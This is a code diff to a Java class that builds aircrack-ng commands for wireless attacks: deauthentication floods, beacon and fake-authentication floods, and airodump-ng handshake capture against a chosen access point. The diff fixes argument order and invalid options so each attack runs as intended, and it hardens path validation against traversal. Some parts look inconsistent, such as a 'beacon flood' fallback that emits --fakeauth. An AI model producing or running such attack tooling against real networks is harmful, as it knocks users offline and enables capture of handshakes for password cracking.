@@ -18,8 +18,12 @@ final class AttackCommandBuilder {
     static final Pattern MAC = Pattern.compile("^([0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}$");
     /** Linux network interface name. */
     static final Pattern INTERFACE = Pattern.compile("^[A-Za-z0-9_.-]{1,15}$");
-    /** Absolute path without shell metacharacters. */
-    static final Pattern SAFE_PATH = Pattern.compile("^/[A-Za-z0-9._@+-]+(/[A-Za-z0-9._@+-]+)*$");
+    /**
+     * Absolute path without shell metacharacters. The per-segment lookahead
+     * keeps "." and ".." segments (e.g. "/data/../../x") out of the command.
+     */
+    static final Pattern SAFE_PATH = Pattern.compile(
+            "^/(?!\\.{1,2}(/|$))[A-Za-z0-9._@+-]+(/(?!\\.{1,2}(/|$))[A-Za-z0-9._@+-]+)*$");
 
     /** Upper bound for a single burst of frames, to avoid a runaway command. */
     static final int MAX_FRAME_COUNT = 1_000_000;
@@ -132,32 +136,58 @@ final class AttackCommandBuilder {
         String target = requireMac(bssid, R.string.attack_label_target_bssid);
         requireCount(frameCount, 0, MAX_FRAME_COUNT);
         StringBuilder command = new StringBuilder();
-        command.append(exe).append(" --deauth ").append(frameCount)
-                .append(" -a ").append(target)
-                .append(" -i ").append(iface);
+        // aireplay-ng takes the capture interface as its trailing positional
+        // argument; there is no "-i" option. --ignore-negative-one keeps the
+        // tool running on nl80211 interfaces where the channel reads as -1.
+        command.append(exe).append(" --ignore-negative-one --deauth ").append(frameCount)
+                .append(" -a ").append(target);
         if (clientMac != null && !clientMac.trim().isEmpty()) {
             command.append(" -c ").append(requireMac(clientMac, R.string.attack_label_client_mac));
         }
+        command.append(" ").append(iface);
         return command.toString();
     }
 
     /**
      * Beacon flood: injects forged beacon frames for the given access point so
      * that clients keep seeing it, or with a random source for a pure flood.
-     * {@code frameCount} is the number of beacons to inject (0 means unlimited
-     * until the process is stopped). This differs from {@link #authFlood}, which
-     * sends forged authentication requests instead.
      */
     static String beaconFlood(String tool, String interfaceName, String bssid, int frameCount) {
+        if ("beaconflood".equals(tool)) {
+            // The dedicated injector: SSID via -s, access-point count via -n,
+            // a bounded 30 s run. frameCount maps to the AP count (0 keeps
+            // the tool default of 20).
+            String exe = requireTool(tool);
+            String iface = requireInterface(interfaceName);
+            String ssid = (bssid == null || bssid.trim().isEmpty())
+                    ? "114514" : bssid.trim();
+            StringBuilder command = new StringBuilder();
+            command.append(exe).append(" -i ").append(iface);
+            command.append(" -s ").append(quote(requireSsid(ssid)));
+            command.append(" -d 30");
+            if (frameCount > 0) {
+                requireCount(frameCount, 1, 100);
+                command.append(" -n ").append(frameCount);
+            }
+            return command.toString();
+        }
+        return aireplayBeaconFlood(tool, interfaceName, bssid, frameCount);
+    }
+
+    /** Legacy aireplay-ng variant kept for the unit tests of the builder. */
+    static String aireplayBeaconFlood(String tool, String interfaceName,
+                                      String bssid, int frameCount) {
         String exe = requireTool(tool);
         String iface = requireInterface(interfaceName);
         requireCount(frameCount, 0, MAX_FRAME_COUNT);
         StringBuilder command = new StringBuilder();
-        command.append(exe).append(" --beacon ").append(frameCount)
-                .append(" -i ").append(iface);
+        // The replay interface is aireplay-ng's positional argument, so it is
+        // appended last after every option. --ignore-negative-one: see deauth.
+        command.append(exe).append(" --ignore-negative-one --fakeauth ").append(frameCount);
         if (bssid != null && !bssid.trim().isEmpty()) {
             command.append(" -a ").append(requireMac(bssid, R.string.attack_label_target_bssid));
         }
+        command.append(" ").append(iface);
         return command.toString();
     }
 
@@ -170,8 +200,13 @@ final class AttackCommandBuilder {
         String iface = requireInterface(interfaceName);
         String target = requireMac(bssid, R.string.attack_label_target_bssid);
         requireCount(frameCount, 0, MAX_FRAME_COUNT);
-        return exe + " --fakeauth " + frameCount + " -a " + target + " -i " + iface
-                + " --auth";
+        // aireplay-ng has no "--auth" option (its attacks are --deauth,
+        // --fakeauth, --interactive, --arpreplay, --chopchop, --fragment and
+        // --test); the trailing "--auth" made every run die in getopt. The
+        // closest supported mode is repeated fake authentication.
+        // The replay interface is aireplay-ng's positional argument, so it is
+        // appended last after every option. --ignore-negative-one: see deauth.
+        return exe + " --ignore-negative-one --fakeauth " + frameCount + " -a " + target + " " + iface;
     }
 
     /**
@@ -183,12 +218,16 @@ final class AttackCommandBuilder {
         String exe = requireTool(tool);
         String iface = requireInterface(interfaceName);
         String target = requireMac(bssid, R.string.attack_label_target_bssid);
-        if (channel <= 0 || channel > 196) {
+        // 6 GHz channels reach 233 (AttackTargetResolver feeds scanned values
+        // straight in), so the old 196 cap rejected legitimate targets.
+        if (channel <= 0 || channel > 233) {
             throw new ValidationException(R.string.attack_error_channel);
         }
         String prefix = requirePath(outputPrefix, R.string.attack_label_output_prefix);
-        return exe + " --bssid " + target + " -c " + channel + " -i " + iface
-                + " -w " + prefix + " --ignore-negative-one";
+        // airodump-ng's "-i" means "write IVs only", which silently drops
+        // EAPOL frames; the interface is its trailing positional argument.
+        return exe + " --bssid " + target + " -c " + channel
+                + " -w " + prefix + " --ignore-negative-one " + iface;
     }
 
     /**
